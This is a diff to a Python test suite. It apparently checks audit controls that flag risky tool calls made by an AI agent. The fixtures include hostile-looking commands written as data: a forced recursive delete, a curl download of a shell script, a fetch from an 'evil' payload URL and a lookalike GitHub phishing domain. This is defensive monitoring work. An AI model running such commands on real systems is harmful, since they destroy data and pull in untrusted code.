@@ -166,6 +166,15 @@ def test_c4_exception(ledger, controls, cmd):
     assert r.result == EXCEPTION and exc_seqs(r) == seqs
 
 
+def test_c4_checks_commands_run_in_the_terminal_panel(ledger, controls):
+    s = S(ledger)
+    s.tool("mcp__terminal__run_in_terminal", {"command": "git status", "cwd": CWD})
+    seqs = s.tool("mcp__terminal__run_in_terminal", {"command": "Remove-Item -Recurse -Force .\\dist", "cwd": CWD})
+    s.tool("mcp__terminal__read_terminal", {"lines": 50})                  # no command: not counted
+    r = run(ledger, controls)["C4"]
+    assert r.result == EXCEPTION and r.population == 2 and exc_seqs(r) == seqs
+
+
 # --- C5 -----------------------------------------------------------------------
 
 def test_domain_matching():
@@ -189,8 +198,9 @@ def test_c5_exception(ledger, controls):
     a = s.tool("WebFetch", {"url": "https://evil.example.com/payload"})
     b = s.tool("PowerShell", {"command": "Invoke-WebRequest -Uri 'https://files.example.net/a.zip' -OutFile a.zip"})
     c = s.tool("mcp__browser__navigate", {"url": "https://github.com.attacker.io/login"})
+    d = s.tool("mcp__terminal__run_in_terminal", {"command": "curl -o x.sh https://dl.example.org/x.sh"})
     r = run(ledger, controls)["C5"]
-    assert r.result == EXCEPTION and exc_seqs(r) == sorted(a + b + c)
+    assert r.result == EXCEPTION and exc_seqs(r) == sorted(a + b + c + d)
 
 
 # --- C6 -----------------------------------------------------------------------
